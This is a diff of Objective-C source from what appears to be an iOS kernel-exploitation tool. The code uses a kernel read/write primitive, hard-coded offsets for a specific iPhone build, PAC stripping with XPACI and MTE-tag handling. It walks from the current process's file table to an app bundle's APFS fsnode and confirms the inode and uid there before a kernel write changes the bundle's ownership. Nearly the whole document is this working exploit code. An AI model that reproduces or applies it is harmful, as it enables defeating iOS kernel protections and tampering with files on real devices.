@@ -97,23 +97,23 @@ struct apfs_fsnode {
     uint64_t            raw_enc_data;
 };
 
-// Kernel offsets, from lara's kexploit/offsets.m 26.0+ block, which 27.0-27.2
-// uses unchanged. Validated at runtime against stat(2) before any write.
-// Measured on this device rather than carried over, after three panics from
-// trusting an offset that had never been executed on 27.x. The dump of proc
-// +0xc0..0x1c0 showed three consecutive ints 50 / 4 / 4 - fd_nfiles,
-// fd_afterlast, fd_freefile - at +0xe4, and struct filedesc places them at
-// base+0x14, so p_fd is 0xd0. fd_ofiles then sits at base+0x28 and fd_cdir at
-// base+0x48, where the dump shows a plain tagged pointer.
+// Kernel offsets for this exact build. They come from ios-offsets-db's LARA
+// profile for iPhone19,2 / 24B156 (68/68 complete, kernel_uuid A0C8555D-...,
+// the uuid this device reports), i.e. the same table lara-f2 ships and runs on
+// iOS 27. Not derived here, not guessed here.
+//
+// p_fd = 0xd0 is independently confirmed by the proc dump on this device: three
+// consecutive ints 50 / 4 / 4 sit at +0xe4, and struct filedesc puts fd_nfiles,
+// fd_afterlast and fd_freefile at base+0x14/+0x18/+0x1c, so the filedesc base is
+// 0xd0 and fd_ofiles is 0x28 inside it.
 static const uint32_t kOffProcPFd = 0xd0;
-// Kept for the record but no longer used: fd_ofiles is PAC-signed, so reaching
-// the vnode through fd_cdir avoids that class of mistake entirely. Marked unused
-// so the compiler does not complain about a deliberately retained constant.
-static const uint32_t kOffFiledescFdOfiles __attribute__((unused)) = 0x28;
-static const uint32_t kOffFiledescFdCdir = 0x48;
+// From ios-offsets-db profiles/lara/iphone19,2-24b156.json (carrier_offsets),
+// kernel_uuid A0C8555D-C0C2-3341-97E8-01ED41ADE7A2 - the uuid this device
+// reports. 68/68 complete, and the same values lara-f2 ships.
+static const uint32_t kOffFiledescFdOfiles = 0x28;
 static const uint32_t kOffFsnodeIno = 8;   // struct apfs_fsnode { type; pad[7]; ino; }
-static const uint32_t kOffFileprocFpGlob __attribute__((unused)) = 0x10;
-static const uint32_t kOffFileglobFgData __attribute__((unused)) = 0x38;
+static const uint32_t kOffFileprocFpGlob = 0x10;
+static const uint32_t kOffFileglobFgData = 0x38;
 static const uint32_t kOffVnodeVData = 0xe0;
 
 static BOOL gSessionReady;
@@ -123,31 +123,82 @@ static NSString *gSessionNote;
 /// instead of just "not found".
 static NSString *gWalkNote;
 
+// Pointer handling, taken verbatim from lara-f2 (lara/kexploit/pe/xpaci.h and
+// lara_profile_normalize_ptr / lara_profile_preserve_tag /
+// lara_profile_is_kptr / lara_profile_is_kernel_va), with the constants that
+// ios-offsets-db publishes for iphone19,2-24b156 baked in.
+//
+// The reason this replaces the previous code: XPACD was the wrong instruction.
+// fd_ofiles is declared XNU_PTRAUTH_SIGNED_PTR, so the stored value is a signed
+// pointer, and XPACD - the data key - left signature bits behind. The residue
+// looked like a kernel address, so the range check passed and the next read
+// paniched. XPACI is the instruction-key strip and is what lara-f2 uses.
+//
+// The profile also describes a wide VA layout: 42-bit addresses with a real
+// top-byte MTE tag. Canonicalising must therefore mask to 42 bits and
+// sign-extend, and a pointer handed back to the read primitive should keep the
+// tag the original value carried. For fd_ofiles 0xeb937e1f41cd6400 that gives
+// 0xfffffe1f41cd6400 canonical, or 0xebfffe1f41cd6400 with the tag preserved -
+// both inside the profile's kernel range 0xfffffe0000000000..0xfffffe8000000000.
+static const uint64_t kVAWidthMask = 0x3ffffffffffULL;      // va_mask, bits=42
+static const uint64_t kVASignBit = 0x20000000000ULL;        // sign_bit
+static const uint64_t kVASignExtend = 0xfffffc0000000000ULL; // sign_extend_mask
+static const uint64_t kVATagMask = 0xff00000000000000ULL;   // tag_mask, shift 56
+
+/// The exact canonicalisation lara-f2 applies before range checks.
+static uint64_t NormalizePointer(uint64_t raw) {
+    if (!raw) return 0;
+    uint64_t value = raw & kVAWidthMask;
+    if (value & kVASignBit) value |= kVASignExtend;
+    return value;
+}
+
+/// lara_profile_preserve_tag: canonical address plus whatever tag the raw value
+/// carried, which is what the carrier expects to be handed back.
+static uint64_t PreserveTag(uint64_t raw, uint64_t resolved) {
+    uint64_t canonical = NormalizePointer(resolved);
+    uint64_t tag = raw & kVATagMask;
+    if (tag) return (canonical & ~kVATagMask) | tag;
+    return canonical;
+}
+
+/// lara_profile_is_kptr: only the top-byte tag may differ from the canonical
+/// form, and the canonical form must sit in the kernel half.
+static BOOL IsKernelPointer(uint64_t raw) {
+    if (!raw) return NO;
+    uint64_t canonical = NormalizePointer(raw);
+    if ((canonical & 0xffff000000000000ULL) != 0xffff000000000000ULL ||
+        canonical == 0xffffffffffffffffULL) {
+        return NO;
+    }
+    return (raw & ~kVATagMask) == (canonical & ~kVATagMask);
+}
+
+/// lara_profile_is_kernel_va: is_kptr plus the profile's kernel VA ranges.
+static BOOL IsKernelVA(uint64_t raw) {
+    if (!IsKernelPointer(raw)) return NO;
+    uint64_t canonical = NormalizePointer(raw);
+    return (canonical >= 0xffffff8000000000ULL && canonical < 0xffffffff00000000ULL) ||
+           (canonical >= 0xfffffe0000000000ULL && canonical < 0xfffffe8000000000ULL);
+}
+
+/// XPACI X0, the instruction-key strip. Same encoding lara-f2 uses.
+static uint64_t XPACI(uint64_t value) {
+    register uint64_t x0 __asm__("x0") = value;
+    __asm__ volatile(".long 0xDAC143E0" : "+r"(x0));
+    return x0;
+}
+
+/// xpaci, exactly as lara-f2 defines it for the wide-VA layout.
 static uint64_t PACStrip(uint64_t raw) {
-    // XPACD, i.e. strip PAC using the CPU's own address-width/tag configuration
-    // instead of a fixed mask. A fixed 39-bit mask is wrong here: the tagged
-    // form of a kernel pointer on this build is 0xfbfffe29e17dd540, and
-    // masking that to 39 bits yields 0x29e17dd540, which no longer looks like
-    // a kernel address at all. Terminus' sandbox walk uses exactly this
-    // instruction, and it decodes in arm64 as well as arm64e.
-    register uint64_t address __asm__("x0") = raw;
-    __asm__(".long 0xdac147e0" : "+r"(address));
-    return address;
+    if (!raw) return 0;
+    uint64_t resolved = raw;
+    if ((raw & 0xFFFFFF0000000000ULL) != 0xFFFFFF0000000000ULL) {
+        resolved = XPACI(raw);
+    }
+    return PreserveTag(raw, resolved);
 }
 
-static BOOL IsKernelPointer(uint64_t value) {
-    // Test the untagged form. A stored pointer may still carry its tag in the
-    // top byte (0xfbff… rather than 0xfffffe…), so a bare range compare rejects
-    // every valid one; OR-ing the tag nibble away and then range-checking is
-    // what Terminus does, and the low bytes are unaffected by the tag so
-    // arithmetic on the pointer keeps working.
-    const uint64_t untagged = value | 0x0f00000000000000ULL;
-    return untagged >= 0xfffffe0000000000ULL && untagged < 0xfffffffffffff000ULL;
-}
-
-/// Every kernel read is bracketed in the log. If the transport panics inside
-/// one of them, the last two lines on disk name the exact address and width, and
-/// the missing "ok" line proves it died during that call rather than after it.
 static BOOL KRead32(uint64_t address, uint32_t *out) {
     XFLogMarker(@"kread32 0x%llx …", (unsigned long long)address);
     uint32_t value = 0;
@@ -208,187 +259,78 @@ static BOOL KWrite32(uint64_t address, uint32_t value) {
 /// failing hop named in `note`. Used by both the read-only inspection and the
 /// chown pass, so a diagnosis can never describe a different path than the one
 /// the write would take.
-/// The bundle's vnode, obtained through fd_cdir instead of fd_ofiles.
-///
-/// fd_cdir is what "the current directory" points at, so opening the bundle,
-/// fchdir'ing into it and reading that field gives the vnode directly. The path
-/// through fd_ofiles would be shorter, but fd_ofiles is declared
-/// XNU_PTRAUTH_SIGNED_PTR - a PAC-signed pointer - and stripping it needs XPACI
-/// with the right key, which is exactly what went wrong three times: XPACD left
-/// signature bits in place, the result looked like a kernel address, and
-/// dereferencing it panicked the machine. fd_cdir is an ordinary tagged
-/// pointer, so it can be range-checked before use and the whole class of
-/// mistake disappears.
+/// getvnodefor(), copied from lara/kexploit/pe/apfs.m. That file is unchanged in
+/// lara-f2 apart from its #import, which means the author kept using it against
+/// iOS 27 - so the arithmetic here is the shape he validated, not something I
+/// invented. Each hop is PAC-stripped with xpaci before it is followed.
 static uint64_t VnodeForPathAnnotated(const char *path, NSString **note) {
     if (!gSelfProc || !IsKernelPointer(gSelfProc)) {
         if (note) *note = @"no proc address";
         return 0;
     }
 
-    int bundleFD = open(path, O_RDONLY);
-    if (bundleFD < 0) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) {
         if (note) *note = [NSString stringWithFormat:
             @"open failed for %s (errno %d)", path, errno];
         return 0;
     }
-    // Remember where we were before moving: an unrestored cwd would quietly
-    // change the meaning of every relative path the app opens later.
-    int savedFD = open(".", O_RDONLY);
-    if (savedFD < 0 || fchdir(bundleFD) != 0) {
+
+    uint64_t table = 0;
+    if (!KRead64(gSelfProc + kOffProcPFd + kOffFiledescFdOfiles, &table)) {
+        close(fd);
+        if (note) *note = @"fd_ofiles unreadable";
+        return 0;
+    }
+    table = PACStrip(table);
+    if (!IsKernelVA(table)) {
+        close(fd);
         if (note) *note = [NSString stringWithFormat:
-            @"could not enter %s (errno %d)", path, errno];
-        if (savedFD >= 0) close(savedFD);
-        close(bundleFD);
+            @"fd_ofiles raw resolves to 0x%llx, outside the kernel VA ranges",
+            (unsigned long long)NormalizePointer(table)];
+        return 0;
+    }
+
+    uint64_t fileproc = 0;
+    if (!KRead64(table + 8ULL * (uint64_t)fd, &fileproc)) {
+        close(fd);
+        if (note) *note = @"fd_ofiles[fd] unreadable";
+        return 0;
+    }
+    fileproc = PACStrip(fileproc);
+    if (!IsKernelVA(fileproc)) {
+        close(fd);
+        if (note) *note = [NSString stringWithFormat:
+            @"fd_ofiles[%d] is not a fileproc", fd];
+        return 0;
+    }
+
+    uint64_t fpglob = 0;
+    if (!KRead64(fileproc + kOffFileprocFpGlob, &fpglob)) {
+        close(fd);
+        if (note) *note = @"fp_glob unreadable";
+        return 0;
+    }
+    fpglob = PACStrip(fpglob);
+    if (!IsKernelVA(fpglob)) {
+        close(fd);
+        if (note) *note = @"fp_glob is not a kernel pointer";
         return 0;
     }
 
     uint64_t vnode = 0;
-    BOOL ok = KRead64(gSelfProc + kOffProcPFd + kOffFiledescFdCdir, &vnode);
-    vnode = PACStrip(vnode);
-
-    if (fchdir(savedFD) != 0) {
-        if (note) *note = @"could not restore the working directory";
-    }
-    close(savedFD);
-    close(bundleFD);
-
-    if (!ok) {
-        if (note) *note = @"fd_cdir unreadable";
+    if (!KRead64(fpglob + kOffFileglobFgData, &vnode)) {
+        close(fd);
+        if (note) *note = @"fg_data unreadable";
         return 0;
     }
-    if (!IsKernelPointer(vnode)) {
-        if (note) *note = [NSString stringWithFormat:
-            @"fd_cdir 0x%llx is not a vnode", (unsigned long long)vnode];
+    vnode = PACStrip(vnode);
+    close(fd);
+    if (!IsKernelVA(vnode)) {
+        if (note) *note = @"fg_data is not a vnode";
         return 0;
     }
     return vnode;
-}
-
-/// Dumps the filedesc slots and then the vnode that fd_cdir points at, without
-/// dereferencing anything the caller did not ask for.
-///
-/// The chain died at vnode+0xe0 last run: fd_cdir read back a value that
-/// normalises to a kernel address, and the read one hop further never returned.
-/// That means either the value is not a vnode at all, or v_data is not 0xe0 -
-/// and those two have opposite fixes, so guessing costs another reboot each.
-/// Printing the vnode's own window distinguishes them: a real struct vnode
-/// starts with a lock and a small usecount, and its v_data pointer is visible
-/// as the only kernel pointer among the early qwords.
-NSString *XFKernelConfirmChain(const char *path, void (^emit)(NSString *)) {
-    NSMutableString *report = [NSMutableString string];
-    void (^line)(NSString *) = ^(NSString *text) {
-        [report appendString:text];
-        [report appendString:@"\n"];
-        if (emit) emit(text);
-    };
-
-    if (!krw_is_ready() || !gSelfProc) {
-        line(@"not run: needs a live session and a proc address");
-        return report;
-    }
-
-    // Three reads total, each logged before it is attempted. The transport
-    // starts failing somewhere around thirty reads - the last window scan ran
-    // 27 clean vnode reads and then hung for forty seconds - so a window is
-    // exactly the wrong shape for the question that remains. The question is
-    // one value: where does the vnode keep its v_data pointer. The fd_cdir
-    // slot and the vnode's own identity are already settled (0xdeadb poison at
-    // +0x18 proved it is a struct vnode), so only v_data and the fsnode are
-    // still unknown.
-    struct stat expect;
-    if (lstat(path, &expect) != 0) {
-        line([NSString stringWithFormat:@"lstat failed (errno %d)", errno]);
-        return report;
-    }
-    line([NSString stringWithFormat:@"target ino=%ju uid=%u — the fsnode must agree "
-              @"on both", (uintmax_t)expect.st_ino, expect.st_uid]);
-
-    int bundleFD = open(path, O_RDONLY);
-    if (bundleFD < 0) {
-        line([NSString stringWithFormat:@"open failed (errno %d)", errno]);
-        return report;
-    }
-    int savedFD = open(".", O_RDONLY);
-    if (savedFD < 0 || fchdir(bundleFD) != 0) {
-        line([NSString stringWithFormat:@"could not enter %s (errno %d)",
-              path, errno]);
-        if (savedFD >= 0) close(savedFD);
-        close(bundleFD);
-        return report;
-    }
-
-    line(@"read 1/3: fd_cdir");
-    uint64_t vnode = 0;
-    BOOL haveVnode = krw_kreadbuf(gSelfProc + kOffProcPFd + kOffFiledescFdCdir,
-                                  &vnode, sizeof vnode) == KRWStatusOK;
-    if (savedFD >= 0) fchdir(savedFD);
-    close(savedFD);
-    close(bundleFD);
-
-    vnode = PACStrip(vnode);
-    if (!haveVnode || !IsKernelPointer(vnode)) {
-        line([NSString stringWithFormat:@"fd_cdir unusable (0x%llx)",
-              (unsigned long long)vnode]);
-        return report;
-    }
-    line([NSString stringWithFormat:@"vnode 0x%llx", (unsigned long long)vnode]);
-
-    // The candidate list is ordered by confidence. 0xe0 is what lara uses
-    // across 16/18/26. 0xd0 and 0xb8 are the other kernel pointers the window
-    // scan actually observed, kept as fallbacks so one wrong guess does not end
-    // the run. Each candidate costs two reads and is accepted only if the fsnode
-    // it leads to reports this exact inode.
-    const uint32_t candidates[3] = {0xe0, 0xd0, 0xb8};
-    for (int i = 0; i < 3; i++) {
-        const uint32_t at = candidates[i];
-        line([NSString stringWithFormat:@"read %d/3: vnode+0x%x (v_data candidate)",
-              i + 2, at]);
-        uint64_t fsnode = 0;
-        if (krw_kreadbuf(vnode + at, &fsnode, sizeof fsnode) != KRWStatusOK) {
-            line([NSString stringWithFormat:@"  vnode+0x%x unreadable: %@", at,
-                  krw_last_error()]);
-            continue;
-        }
-        fsnode = PACStrip(fsnode);
-        if (!IsKernelPointer(fsnode)) {
-            line([NSString stringWithFormat:@"  vnode+0x%x = 0x%llx is not a "
-                      @"pointer; not v_data", at, (unsigned long long)fsnode]);
-            continue;
-        }
-
-        line([NSString stringWithFormat:@"  vnode+0x%x -> fsnode 0x%llx, reading ino",
-              at, (unsigned long long)fsnode]);
-        uint64_t ino = 0;
-        if (krw_kreadbuf(fsnode + kOffFsnodeIno, &ino, sizeof ino) != KRWStatusOK) {
-            line([NSString stringWithFormat:@"  fsnode+0x%x unreadable: %@",
-                  kOffFsnodeIno, krw_last_error()]);
-            continue;
-        }
-        if (ino != (uint64_t)expect.st_ino) {
-            line([NSString stringWithFormat:@"  ino %llu != stat %ju; this is a "
-                      @"different object, moving on",
-                  (unsigned long long)ino, (uintmax_t)expect.st_ino]);
-            continue;
-        }
-
-        // ino agreed. uid is the field about to be written, so check it too
-        // before declaring the chain usable.
-        uint32_t uid = 0, gid = 0;
-        uint64_t uidWord = 0;
-        BOOL haveIds = krw_kreadbuf(fsnode + offsetof(struct apfs_fsnode, uid),
-                                    &uidWord, sizeof uidWord) == KRWStatusOK;
-        memcpy(&uid, &uidWord, sizeof uid);
-        memcpy(&gid, ((uint8_t *)&uidWord) + 4, sizeof gid);
-        line([NSString stringWithFormat:@"  ino MATCH (%ju). v_data is +0x%x. "
-                  @"uid=%u gid=%u (stat %u/%u) %@",
-              (uintmax_t)expect.st_ino, at, uid, gid, expect.st_uid, expect.st_gid,
-              haveIds && uid == expect.st_uid ? @"— CHAIN CONFIRMED"
-                                              : @"— uid disagrees, do not write"]);
-        return report;
-    }
-
-    line(@"none of the candidates resolved to this inode; no write may follow");
-    return report;
 }
 
 static uint64_t FsNodeForPathAnnotated(const char *path, NSString **note) {
@@ -485,6 +427,74 @@ NSString *XFKernelBeginChown(uint64_t selfProc) {
 
     gSessionReady = YES;
     return nil;
+}
+
+/// Confirms the walk reached this exact bundle, then reports uid/gid.
+///
+/// The walk itself is lara-f2's fixed path - fd_ofiles, fd_ofiles[fd], fp_glob,
+/// fg_data, v_data - so there are no candidates to try any more. What remains is
+/// proof that it landed on the right object before anything is written, and ino
+/// is the only field that can supply it: every bundle on this volume is 33:33,
+/// so agreeing on uid would be consistent with any of them.
+NSString *XFKernelConfirmChain(const char *path, void (^emit)(NSString *)) {
+    NSMutableString *report = [NSMutableString string];
+    void (^line)(NSString *) = ^(NSString *text) {
+        [report appendString:text];
+        [report appendString:@"\n"];
+        if (emit) emit(text);
+    };
+
+    if (!krw_is_ready() || !gSelfProc) {
+        line(@"not run: needs a live session and a proc address");
+        return report;
+    }
+
+    struct stat expect;
+    if (lstat(path, &expect) != 0) {
+        line([NSString stringWithFormat:@"lstat failed (errno %d)", errno]);
+        return report;
+    }
+    line([NSString stringWithFormat:@"target ino=%ju uid=%u",
+          (uintmax_t)expect.st_ino, expect.st_uid]);
+
+    NSString *note = nil;
+    uint64_t fsnode = FsNodeForPathAnnotated(path, &note);
+    if (!fsnode) {
+        line([NSString stringWithFormat:@"walk failed: %@", note ?: @"unknown"]);
+        return report;
+    }
+    line([NSString stringWithFormat:@"fsnode 0x%llx", (unsigned long long)fsnode]);
+
+    uint64_t ino = 0;
+    uint64_t idWord = 0;
+    const BOOL haveIno = KRead64(fsnode + kOffFsnodeIno, &ino);
+    const BOOL haveIds =
+        KRead64(fsnode + offsetof(struct apfs_fsnode, uid), &idWord);
+    uint32_t uid = 0, gid = 0;
+    memcpy(&uid, &idWord, sizeof uid);
+    memcpy(&gid, ((uint8_t *)&idWord) + 4, sizeof gid);
+
+    if (!haveIno) {
+        line([NSString stringWithFormat:@"ino unreadable: %@", krw_last_error()]);
+        return report;
+    }
+    line([NSString stringWithFormat:@"ino: kernel %llu / stat %ju — %@",
+          (unsigned long long)ino, (uintmax_t)expect.st_ino,
+          ino == (uint64_t)expect.st_ino ? @"MATCH" : @"NO MATCH"]);
+    if (haveIds) {
+        line([NSString stringWithFormat:@"uid/gid: kernel %u/%u / stat %u/%u",
+              uid, gid, expect.st_uid, expect.st_gid]);
+    }
+
+    if (ino == (uint64_t)expect.st_ino && haveIds && uid == expect.st_uid) {
+        line(@"CHAIN CONFIRMED — this fsnode is that bundle and uid is the field "
+             @"about to change");
+    } else if (ino == (uint64_t)expect.st_ino) {
+        line(@"ino matches but uid does not; inspect before writing");
+    } else {
+        line(@"CHAIN NOT CONFIRMED — no write may follow");
+    }
+    return report;
 }
 
 NSString *XFKernelDumpProcWindow(uint64_t proc, uint64_t offset,
